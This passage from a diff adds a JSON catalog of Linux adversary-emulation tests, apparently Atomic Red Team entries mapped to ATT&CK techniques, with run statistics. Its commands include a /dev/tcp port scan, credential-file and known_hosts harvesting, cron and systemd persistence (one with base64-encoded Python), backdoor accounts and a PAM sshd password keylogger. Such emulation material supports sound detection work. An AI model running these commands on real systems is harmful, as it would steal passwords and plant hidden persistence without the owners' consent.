+    "discovery"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "a700a94fea368d729fc80dee172fb09a",
+   "name": "Examine password complexity policy - CentOS/RHEL 7.x",
+   "technique_id": "T1201",
+   "technique_name": "Password Policy Discovery",
+   "command": "cat /etc/security/pwquality.conf",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 4,
+    "ran_invisible": 4
+   }
+  },
+  {
+   "ability_id": "0668def8f7c53352ae0d3a83b2b6a804",
+   "name": "Identifying Network Shares - Linux",
+   "technique_id": "T1083",
+   "technique_name": "File and Directory Discovery",
+   "command": "findmnt -t nfs",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "14ac7c3eef77491140e1de606e9b577a",
+   "name": "Account Enumeration with LDAPDomainDump",
+   "technique_id": "T1087.002",
+   "technique_name": "Account Discovery: Domain Account",
+   "command": "ldapdomaindump -u domain\\user -p password 127.0.0.1 -o /tmp/T1087",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "8acfd16975bca1d9a7d03473196f38b5",
+   "name": "Enumerate all accounts (Local)",
+   "technique_id": "T1087.001",
+   "technique_name": "Account Discovery: Local Account",
+   "command": "cat /etc/passwd > /tmp/T1087.001.txt; cat /tmp/T1087.001.txt",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "951db745152c76be2fb5195f2e3044ef",
+   "name": "Show if a user account has ever logged in remotely",
+   "technique_id": "T1087.001",
+   "technique_name": "Account Discovery: Local Account",
+   "command": "[ \"$(uname)\" = 'FreeBSD' ] && cmd=\"lastlogin\" || cmd=\"lastlog\" ; $cmd > /tmp/T1087.001.txt; cat /tmp/T1087.001.txt",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "3c73b47eb1df2065b8f45449b754c859",
+   "name": "Remote System Discovery - ip route",
+   "technique_id": "T1018",
+   "technique_name": "Remote System Discovery",
+   "command": "ip route show",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "62b88a98e32cac28c744db4fcad3a0dd",
+   "name": "Port Scan",
+   "technique_id": "T1046",
+   "technique_name": "Network Service Discovery",
+   "command": "for port in {1..65535}; do (2>/dev/null echo >/dev/tcp/192.168.1.1/$port) && echo port $port is open ; done",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "ea3340f2148eb5c7efaf1f3876c3e64f",
+   "name": "Hostname Discovery",
+   "technique_id": "T1082",
+   "technique_name": "System Information Discovery",
+   "command": "hostname",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "5dc18734d00911b83945ea56d636a247",
+   "name": "Permission Groups Discovery (Local)",
+   "technique_id": "T1069.001",
+   "technique_name": "Permission Groups Discovery: Local Groups",
+   "command": "if [ -x \"$(command -v dscacheutil)\" ]; then dscacheutil -q group; else echo \"dscacheutil is missing from the machine. skipping...\"; fi;; if [ -x \"$(command -v dscl)\" ]; then dscl . -list /Groups; else echo \"dscl is missing from the machine. skipping...\"; fi;; if [ -x \"$(command -v groups)\" ]; then groups; else echo \"groups is missing from the machine. skipping...\"; fi;; if [ -x \"$(command -v id)\" ]; then id; else echo \"id is missing from the machine. skipping...\"; fi;; if [ -x \"$(command -v getent)\" ]; then getent group; else echo \"getent is missing from the machine. skipping...\"; fi;; cat /etc/group",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "5fdbb087d71613a73117423ef56c68ab",
+   "name": "Examine password complexity policy - Ubuntu",
+   "technique_id": "T1201",
+   "technique_name": "Password Policy Discovery",
+   "command": "cat /etc/pam.d/common-password",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "9c295ff0c3a5790e1d3d9087fa8ba725",
+   "name": "Enumerate SSH Configuration",
+   "technique_id": "T1018",
+   "technique_name": "Remote System Discovery",
+   "command": "find / -name \"known_hosts\" -type f 2>/dev/null | while read -r file; do echo \"=== $file ===\" >> /tmp/ssh_enum.txt; cat \"$file\" >> /tmp/ssh_enum.txt; done",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "262940d24f2ae038e7b0f3e008c30619",
+   "name": "Linux VM Check via Hardware",
+   "technique_id": "T1082",
+   "technique_name": "System Information Discovery",
+   "command": "if [ -f /sys/class/dmi/id/bios_version ]; then cat /sys/class/dmi/id/bios_version | grep -i amazon; fi; if [ -f /sys/class/dmi/id/product_name ]; then cat /sys/class/dmi/id/product_name | grep -i \"Droplet\\|HVM\\|VirtualBox\\|VMware\"; fi; if [ -f /sys/class/dmi/id/chassis_vendor ]; then cat /sys/class/dmi/id/chassis_vendor | grep -i \"Xen\\|Bochs\\|QEMU\"; fi; if [ -x \"$(command -v dmidecode)\" ]; then sudo dmidecode | grep -i \"microsoft\\|vmware\\|virtualbox\\|quemu\\|domu\"; fi; if [ -f /proc/scsi/scsi ]; then cat /proc/scsi/scsi | grep -i \"vmware\\|vbox\"; fi; if [ -f /proc/ide/hd0/model ]; then cat /proc/ide/hd0/model | grep -i \"vmware\\|vbox\\|qemu\\|virtual\"; fi; if [ -x \"$(command -v lspci)\" ]; then sudo lspci | grep -i \"vmware\\|virtualbox\"; fi; if [ -x \"$(command -v lscpu)\" ]; then sudo lscpu | grep -i \"Xen\\|KVM\\|Microsoft\"; fi",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 1,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "ecd9732b3267b5bb4e2dbca15d4a7317",
+   "name": "System Service Discovery - Linux init scripts",
+   "technique_id": "T1007",
+   "technique_name": "System Service Discovery",
+   "command": "echo \"[*] Listing SysV init scripts (/etc/init.d):\"; if [ -d /etc/init.d ]; then ls -l /etc/init.d; else echo \"/etc/init.d not present on this system\"; fi; echo; echo \"[*] Listing runlevel directories (/etc/rc*.d):\"; ls -ld /etc/rc*.d 2>/dev/null || echo \"No /etc/rc*.d directories found\"",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 2,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "c14d761d0a6ca20d051b21dc2a9be7a8",
+   "name": "Linux VM Check via Kernel Modules",
+   "technique_id": "T1082",
+   "technique_name": "System Information Discovery",
+   "command": "sudo lsmod | grep -i \"vboxsf\\|vboxguest\"; sudo lsmod | grep -i \"vmw_baloon\\|vmxnet\"; sudo lsmod | grep -i \"xen-vbd\\|xen-vnif\"; sudo lsmod | grep -i \"virtio_pci\\|virtio_net\"; sudo lsmod | grep -i \"hv_vmbus\\|hv_blkvsc\\|hv_netvsc\\|hv_utils\\|hv_storvsc\"",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 0,
+    "failed": 1,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "66c01f9c4c3d2e8237c89ab312fc4049",
+   "name": "List opened files by user",
+   "technique_id": "T1087.001",
+   "technique_name": "Account Discovery: Local Account",
+   "command": "username=$(id -u -n) && lsof -u $username",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0
+  },
+  {
+   "ability_id": "bd129a1095db2189a251359d5dac6553",
+   "name": "Nix File and Directory Discovery 2",
+   "technique_id": "T1083",
+   "technique_name": "File and Directory Discovery",
+   "command": "cd $HOME && find . -print | sed -e 's;[^/]*/;|__;g;s;__|; |;g' > /tmp/T1083.txt; if [ -f /etc/mtab ]; then cat /etc/mtab >> /tmp/T1083.txt; fi;; find . -type f -iname *.pdf >> /tmp/T1083.txt; cat /tmp/T1083.txt; find . -type f -name \".*\"",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "4370001012f5f0df001269627b4737e9",
+   "name": "System Owner/User Discovery",
+   "technique_id": "T1033",
+   "technique_name": "System Owner/User Discovery",
+   "command": "users; w; who",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 1,
+    "failed": 0,
+    "ran_invisible": 1
+   }
+  },
+  {
+   "ability_id": "c094dbd7b13ef134c59b6c211c4bb5ba",
+   "name": "Discover System Language by Environment Variable Query",
+   "technique_id": "T1614.001",
+   "technique_name": "System Location Discovery: System Language Discovery",
+   "command": "env | grep LANG; printenv LANG; set | grep LANG",
+   "tactics": [
+    "discovery"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "97eb1eb07611c5f98768250b1b705a67",
+   "name": "Trap SIGINT",
+   "technique_id": "T1546.005",
+   "technique_name": "Event Triggered Execution: Trap",
+   "command": "bash -c 'trap \"nohup sh $PathToAtomicsFolder/T1546.005/src/echo-art-fish.sh\" SIGINT && kill -SIGINT $$'",
+   "tactics": [
+    "persistence",
+    "privilege-escalation"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 4,
+    "failed": 0,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "4e1f494980c18a59696b196d51ca5732",
+   "name": "GOT Injection",
+   "technique_id": "T1055.009",
+   "technique_name": "Process Injection: Proc Memory",
+   "command": "PathToAtomicsFolder/T1055.009/bin/got_injection",
+   "tactics": [
+    "privilege-escalation",
+    "stealth"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "62469d6273b0afe8914c916629bc4f81",
+   "name": "Create/Append to .bash_logout",
+   "technique_id": "T1546.004",
+   "technique_name": "Event Triggered Execution: Unix Shell Configuration Modification",
+   "command": "useradd --create-home --shell /bin/bash art; su -l art -c \"echo 'echo \\\"Atomic Red Team was here... T1546.004\\\" >> /home/art/art.txt' >> /home/art/.bash_logout; exit\"",
+   "tactics": [
+    "persistence",
+    "privilege-escalation"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 7,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "78c03eac53060523b4eef3ad473d218c",
+   "name": "Add command to .bashrc",
+   "technique_id": "T1546.004",
+   "technique_name": "Event Triggered Execution: Unix Shell Configuration Modification",
+   "command": "echo 'echo \"Hello from Atomic Red Team T1546.004\" > /tmp/T1546.004' >> ~/.bashrc",
+   "tactics": [
+    "persistence",
+    "privilege-escalation"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 6,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "2d5466e4b31c7db0860642bce47ef5ca",
+   "name": "Detect Virtualization Environment (Linux)",
+   "technique_id": "T1497.001",
+   "technique_name": "Virtualization/Sandbox Evasion: System Checks",
+   "command": "if (systemd-detect-virt) then echo \"Virtualization Environment detected\"; fi;; if (sudo dmidecode | egrep -i 'manufacturer|product|vendor' | grep -iE 'Oracle|VirtualBox|VMWare|Parallels') then echo \"Virtualization Environment detected\"; fi;",
+   "tactics": [
+    "discovery",
+    "stealth"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 2,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "7e2dc6c4605119184437dbc8cdb80265",
+   "name": "Trap EXIT",
+   "technique_id": "T1546.005",
+   "technique_name": "Event Triggered Execution: Trap",
+   "command": "bash -c 'trap \"nohup sh $PathToAtomicsFolder/T1546.005/src/echo-art-fish.sh\" EXIT'",
+   "tactics": [
+    "persistence",
+    "privilege-escalation"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 4,
+    "failed": 0,
+    "ran_invisible": 4
+   }
+  },
+  {
+   "ability_id": "3d4732e94edec084f95224e4169c767d",
+   "name": "Shared Library Injection via LD_PRELOAD",
+   "technique_id": "T1574.006",
+   "technique_name": "Hijack Execution Flow: Dynamic Linker Hijacking",
+   "command": "LD_PRELOAD=/tmp/T1574006.so ls",
+   "tactics": [
+    "execution",
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 4,
+    "failed": 0,
+    "ran_invisible": 4
+   }
+  },
+  {
+   "ability_id": "a9a7e30a21e6a7b5c28c9f0e41a293c0",
+   "name": "Create SysV Service",
+   "technique_id": "T1543.002",
+   "technique_name": "Create or Modify System Process: Systemd Service",
+   "command": "echo '#\\!/bin/sh' > /usr/local/etc/rc.d/art-test; echo ' ' >> /usr/local/etc/rc.d/art-test; echo '#' >> /usr/local/etc/rc.d/art-test; echo '# PROVIDE: art-test' >> /usr/local/etc/rc.d/art-test; echo '# REQUIRE: LOGIN' >> /usr/local/etc/rc.d/art-test; echo '# KEYWORD: shutdown' >> /usr/local/etc/rc.d/art-test; echo ' ' >> /usr/local/etc/rc.d/art-test; echo '. /etc/rc.subr' >> /usr/local/etc/rc.d/art-test; echo ' ' >> /usr/local/etc/rc.d/art-test; echo 'name=\"art_test\"' >> /usr/local/etc/rc.d/art-test; echo 'rcvar=art_test_enable' >> /usr/local/etc/rc.d/art-test; echo 'load_rc_config ${name}' >> /usr/local/etc/rc.d/art-test; echo 'command=\"/usr/bin/touch\"' >> /usr/local/etc/rc.d/art-test; echo 'start_cmd=\"art_test_start\"' >> /usr/local/etc/rc.d/art-test; echo '' >> /usr/local/etc/rc.d/art-test; echo 'art_test_start()' >> /usr/local/etc/rc.d/art-test     ; echo '{' >> /usr/local/etc/rc.d/art-test; echo '  ${command} /tmp/art-test.marker' >> /usr/local/etc/rc.d/art-test; echo '}' >> /usr/local/etc/rc.d/art-test; echo ' ' >> /usr/local/etc/rc.d/art-test     ; echo 'run_rc_command \"$1\"' >> /usr/local/etc/rc.d/art-test; chmod +x /usr/local/etc/rc.d/art-test; service art-test enable; service art-test start",
+   "tactics": [
+    "persistence",
+    "privilege-escalation"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 5,
+    "ran_invisible": 5
+   }
+  },
+  {
+   "ability_id": "432049c974d0f8ac5267944268524418",
+   "name": "Instruction Overwrite Jump",
+   "technique_id": "T1055.009",
+   "technique_name": "Process Injection: Proc Memory",
+   "command": "PathToAtomicsFolder/T1055.009/bin/instruction_overwrite_jump",
+   "tactics": [
+    "privilege-escalation",
+    "stealth"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 4,
+    "ran_invisible": 4
+   }
+  },
+  {
+   "ability_id": "c2a848aa90f93dbb8ab3f16fece23c7f",
+   "name": "Create Systemd Service file,  Enable the service , Modify and Reload the service.",
+   "technique_id": "T1543.002",
+   "technique_name": "Create or Modify System Process: Systemd Service",
+   "command": "echo \"#!/bin/bash\" > /etc/init.d/T1543.002; echo \"### BEGIN INIT INFO\" >> /etc/init.d/T1543.002; echo \"# Provides : Atomic Test T1543.002\" >> /etc/init.d/T1543.002; echo \"# Required-Start: \\$all\" >> /etc/init.d/T1543.002; echo \"# Required-Stop : \" >> /etc/init.d/T1543.002; echo \"# Default-Start: 2 3 4 5\" >> /etc/init.d/T1543.002; echo \"# Default-Stop: \" >> /etc/init.d/T1543.002; echo \"# Short Description: Atomic Test for Systemd Service Creation\" >> /etc/init.d/T1543.002; echo \"### END INIT INFO\" >> /etc/init.d/T1543.002; echo \"python3 -c \\\"import os, base64;exec(base64.b64decode('aW1wb3J0IG9zCm9zLnBvcGVuKCdlY2hvIGF0b21pYyB0ZXN0IGZvciBDcmVhdGluZyBTeXN0ZW1kIFNlcnZpY2UgVDE1NDMuMDAyID4gL3RtcC9UMTU0My4wMDIuc3lzdGVtZC5zZXJ2aWNlLmNyZWF0aW9uJykK')) \\\" \" >> /etc/init.d/T1543.002; chmod +x /etc/init.d/T1543.002; if [ $(cat /etc/os-release | grep -i ID=ubuntu) ] || [ $(cat /etc/os-release | grep -i ID=kali) ]; then update-rc.d T1543.002 defaults; elif [ $(cat /etc/os-release | grep -i 'ID=\"centos\"') ]; then chkconfig T1543.002 on ; else echo \"Please run this test on Ubnutu , kali OR centos\" ; fi; systemctl enable T1543.002; systemctl start T1543.002; echo \"python3 -c \\\"import os, base64;exec(base64.b64decode('aW1wb3J0IG9zCm9zLnBvcGVuKCdlY2hvIGF0b21pYyB0ZXN0IGZvciBtb2RpZnlpbmcgYSBTeXN0ZW1kIFNlcnZpY2UgVDE1NDMuMDAyID4gL3RtcC9UMTU0My4wMDIuc3lzdGVtZC5zZXJ2aWNlLm1vZGlmaWNhdGlvbicpCg=='))\\\"\" | sudo tee -a /etc/init.d/T1543.002; systemctl daemon-reload; systemctl restart T1543.002",
+   "tactics": [
+    "persistence",
+    "privilege-escalation"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 7,
+    "ran_invisible": 5
+   }
+  },
+  {
+   "ability_id": "3d54119723447ccbadcc4c87f581f9c6",
+   "name": "MITM Proxy Injection",
+   "technique_id": "T1659",
+   "technique_name": "Content Injection",
+   "command": "curl -skI --proxy http://127.0.0.1:8080 http://example.com > /tmp/curl_out.txt; grep \"X-Atomic\" /tmp/curl_out.txt || (cat /tmp/curl_out.txt && exit 1); curl -sk --proxy http://127.0.0.1:8080 http://example.com > /tmp/atomic_t1659_page.html; grep -q \"Atomic T1659 Injection\" /tmp/atomic_t1659_page.html || (head -20 /tmp/atomic_t1659_page.html; exit 1)",
+   "tactics": [
+    "command-and-control",
+    "initial-access"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 9,
+    "ran_invisible": 8
+   }
+  },
+  {
+   "ability_id": "b7a4a64f2b422ab95be4e7322de0a00c",
+   "name": "Cron - Add script to /var/spool/cron/crontabs/ folder",
+   "technique_id": "T1053.003",
+   "technique_name": "Scheduled Task/Job: Cron",
+   "command": "echo \"echo 'Hello from Atomic Red Team' > /tmp/atomic.log\" >> /var/spool/cron/crontabs/persistevil",
+   "tactics": [
+    "execution",
+    "persistence",
+    "privilege-escalation"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 9,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "01d1dfec9efbf1f20ee65df03209cf5b",
+   "name": "Append to the system shell profile",
+   "technique_id": "T1546.004",
+   "technique_name": "Event Triggered Execution: Unix Shell Configuration Modification",
+   "command": "echo '# Hello from Atomic Red Team T1546.004' >> /etc/profile",
+   "tactics": [
+    "persistence",
+    "privilege-escalation"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 7,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "6b295552135cc0e55b6868e35b72a60d",
+   "name": "Create local account (Linux)",
+   "technique_id": "T1078.003",
+   "technique_name": "Valid Accounts: Local Accounts",
+   "command": "password=$(openssl passwd -1 art); ([ \"$(uname)\" = 'Linux' ] && useradd --shell /bin/bash --create-home --password $password art) || (pw useradd art -g wheel -s /bin/sh && (echo $password | pw mod user testuser1 -h 0)); su art -c \"whoami; exit\"",
+   "tactics": [
+    "initial-access",
+    "persistence",
+    "privilege-escalation",
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 32,
+    "failed": 0,
+    "ran_invisible": 5
+   }
+  },
+  {
+   "ability_id": "fdff1186a7e11ef2239a1042f50a9fd5",
+   "name": "Reactivate a locked/expired account (Linux)",
+   "technique_id": "T1078.003",
+   "technique_name": "Valid Accounts: Local Accounts",
+   "command": "useradd --shell /bin/bash --create-home --password $(openssl passwd -1 art) art; usermod --lock art; usermod --expiredate \"1\" art; usermod --unlock art; usermod --expiredate \"99999\" art; su -c whoami art",
+   "tactics": [
+    "initial-access",
+    "persistence",
+    "privilege-escalation",
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 34,
+    "failed": 0,
+    "ran_invisible": 2
+   }
+  },
+  {
+   "ability_id": "10b1cc0b5910482f6d659c1db3710b35",
+   "name": "Cron - Replace crontab with referenced file",
+   "technique_id": "T1053.003",
+   "technique_name": "Scheduled Task/Job: Cron",
+   "command": "crontab -l > /tmp/notevil; echo \"* * * * * /tmp/evil.sh\" > /tmp/persistevil && crontab /tmp/persistevil",
+   "tactics": [
+    "execution",
+    "persistence",
+    "privilege-escalation"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 14,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "f46fcebae29a2bde63127a3bcee47d23",
+   "name": "Add command to .bash_profile",
+   "technique_id": "T1546.004",
+   "technique_name": "Event Triggered Execution: Unix Shell Configuration Modification",
+   "command": "echo 'echo \"Hello from Atomic Red Team T1546.004\" > /tmp/T1546.004' >> ~/.bash_profile",
+   "tactics": [
+    "persistence",
+    "privilege-escalation"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 7,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "a2f4981aa23614831c5b01d89283b7e6",
+   "name": "Delay execution with ping",
+   "technique_id": "T1497.003",
+   "technique_name": "Virtualization/Sandbox Evasion: Time Based Checks",
+   "command": "ping -c 250 8.8.8.8 > /dev/null; whoami",
+   "tactics": [
+    "discovery",
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 4,
+    "failed": 0,
+    "ran_invisible": 4
+   }
+  },
+  {
+   "ability_id": "dc594307cc6b1ed451b35e51f192dbac",
+   "name": "Packet Capture Linux socket AF_INET,SOCK_PACKET,UDP with sudo",
+   "technique_id": "T1040",
+   "technique_name": "Network Sniffing",
+   "command": "sudo /tmp/t1040_linux_pcapdemo -4 -P -p 17 -t 3",
+   "tactics": [
+    "credential-access",
+    "discovery"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 4,
+    "ran_invisible": 4
+   }
+  },
+  {
+   "ability_id": "6de55cdb0e4e9cc25ea32b66d93d3039",
+   "name": "Create a system level transient systemd service and timer",
+   "technique_id": "T1053.006",
+   "technique_name": "Scheduled Task/Job: Systemd Timers",
+   "command": "systemd-run --unit=Atomic-Red-Team --on-calendar '*:0/1' /bin/sh -c 'echo \"$(date) $(whoami)\" >>/tmp/log'",
+   "tactics": [
+    "execution",
+    "persistence",
+    "privilege-escalation"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 3,
+    "ran_invisible": 3
+   }
+  },
+  {
+   "ability_id": "f0e294c25efe6c5a459c2e353f586b10",
+   "name": "Create a user level transient systemd service and timer",
+   "technique_id": "T1053.006",
+   "technique_name": "Scheduled Task/Job: Systemd Timers",
+   "command": "systemd-run --user --unit=Atomic-Red-Team --on-calendar '*:0/1' /bin/sh -c 'echo \"$(date) $(whoami)\" >>/tmp/log'",
+   "tactics": [
+    "execution",
+    "persistence",
+    "privilege-escalation"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 6,
+    "ran_invisible": 6
+   }
+  },
+  {
+   "ability_id": "b52cfdbe25a4907867c8a7a4d639e471",
+   "name": "SSHD PAM keylogger",
+   "technique_id": "T1056.001",
+   "technique_name": "Input Capture: Keylogging",
+   "command": "cp -v /etc/pam.d/sshd /tmp/; echo \"session required pam_tty_audit.so disable=* enable=* open_only log_passwd\" >> /etc/pam.d/sshd; systemctl restart sshd; systemctl restart auditd; ssh ubuntu@localhost ; whoami; sudo su; whoami; exit; exit",
+   "tactics": [
+    "collection",
+    "credential-access"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 19,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "cf431ce197139329cceb7adfe08fe6fc",
+   "name": "Cron - Add script to all cron subfolders",
+   "technique_id": "T1053.003",
+   "technique_name": "Scheduled Task/Job: Cron",
+   "command": "echo \"echo 'Hello from Atomic Red Team' > /tmp/atomic.log\" > /etc/cron.daily/persistevil; echo \"echo 'Hello from Atomic Red Team' > /tmp/atomic.log\" > /etc/cron.hourly/persistevil; echo \"echo 'Hello from Atomic Red Team' > /tmp/atomic.log\" > /etc/cron.monthly/persistevil; echo \"echo 'Hello from Atomic Red Team' > /tmp/atomic.log\" > /etc/cron.weekly/persistevil",
+   "tactics": [
+    "execution",
+    "persistence",
+    "privilege-escalation"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 8,
+    "failed": 4,
+    "ran_invisible": 4
+   }
+  },
+  {
+   "ability_id": "23a55c307920b731e16aa89f32d18f7a",
+   "name": "Packet Capture Linux socket AF_INET,SOCK_RAW,TCP with sudo",
+   "technique_id": "T1040",
+   "technique_name": "Network Sniffing",
+   "command": "sudo /tmp/t1040_linux_pcapdemo -4 -p 6 -t 3",
+   "tactics": [
+    "credential-access",
+    "discovery"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 4,
+    "ran_invisible": 4
+   }
+  },
+  {
+   "ability_id": "da912f911c137cb52199c830f00a0da5",
+   "name": "Cron - Add script to /etc/cron.d folder",
+   "technique_id": "T1053.003",
+   "technique_name": "Scheduled Task/Job: Cron",
+   "command": "echo \"echo '*/5     *       *       *       *       root    echo \"Hello from Atomic Red Team\"' > /tmp/atomic.log\" > /etc/cron.d/persistevil",
+   "tactics": [
+    "execution",
+    "persistence",
+    "privilege-escalation"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 5,
+    "failed": 5,
+    "ran_invisible": 5
+   }
+  },
+  {
+   "ability_id": "f445268c449a00ff648fb324793cbaaf",
+   "name": "Login as nobody (Linux)",
+   "technique_id": "T1078.003",
+   "technique_name": "Valid Accounts: Local Accounts",
+   "command": "cat /etc/passwd |grep nobody; chsh --shell /bin/bash nobody; usermod --password $(openssl passwd -1 nobody) nobody; su -c \"whoami\" nobody",
+   "tactics": [
+    "initial-access",
+    "persistence",
+    "privilege-escalation",
+    "stealth"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 37,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "eb3b0ba895ee29ff4a1b4a3ed94a8a57",
+   "name": "TeamPCP Aqua Trivy Persistence",
+   "technique_id": "T1543.002",
+   "technique_name": "Create or Modify System Process: Systemd Service",
+   "command": "mkdir -p $HOME/.config/systemd/user; cp \"7c8236_sysmon.py\" \"$HOME/.config/systemd/user/sysmon.py\"; echo \"[Unit]\" > $HOME/.config/systemd/user/sysmon.service; echo \"Description=System Monitor Service\" >> $HOME/.config/systemd/user/sysmon.service; echo \"\" >> $HOME/.config/systemd/user/sysmon.service; echo \"[Service]\" >> $HOME/.config/systemd/user/sysmon.service; echo \"Type=simple\" >> $HOME/.config/systemd/user/sysmon.service; echo \"ExecStart=/usr/bin/python3 $HOME/.config/systemd/user/sysmon.py \\\"/tmp/pglog\\\"\" >> $HOME/.config/systemd/user/sysmon.service; echo \"Restart=always\" >> $HOME/.config/systemd/user/sysmon.service; echo \"\" >> $HOME/.config/systemd/user/sysmon.service; echo \"[Install]\" >> $HOME/.config/systemd/user/sysmon.service; echo \"WantedBy=default.target\" >> $HOME/.config/systemd/user/sysmon.service; systemctl --user daemon-reload; systemctl --user enable sysmon.service; systemctl --user start sysmon.service; loginctl enable-linger $USER",
+   "tactics": [
+    "persistence",
+    "privilege-escalation"
+   ],
+   "weight": 0.0,
+   "observed": {
+    "ok": 0,
+    "failed": 4,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "0739c2e7c60bf7703b36a4f8f3480ccc",
+   "name": "System shell profile scripts",
+   "technique_id": "T1546.004",
+   "technique_name": "Event Triggered Execution: Unix Shell Configuration Modification",
+   "command": "echo '# Atomic Red Team was here... T1546.004' >> /etc/profile.d/bash_completion.sh",
+   "tactics": [
+    "persistence",
+    "privilege-escalation"
+   ],
+   "weight": 1.0,
+   "observed": {
+    "ok": 5,
+    "failed": 0,
+    "ran_invisible": 0
+   }
+  },
+  {
+   "ability_id": "85b65557f13a6fe02e9fa2b1531d2fe3",
+   "name": "Python Startup Hook - atomic_hook.pth (Linux)",
+   "technique_id": "T1546.018",
+   "technique_name": "Event Triggered Execution: Python Startup Hooks",
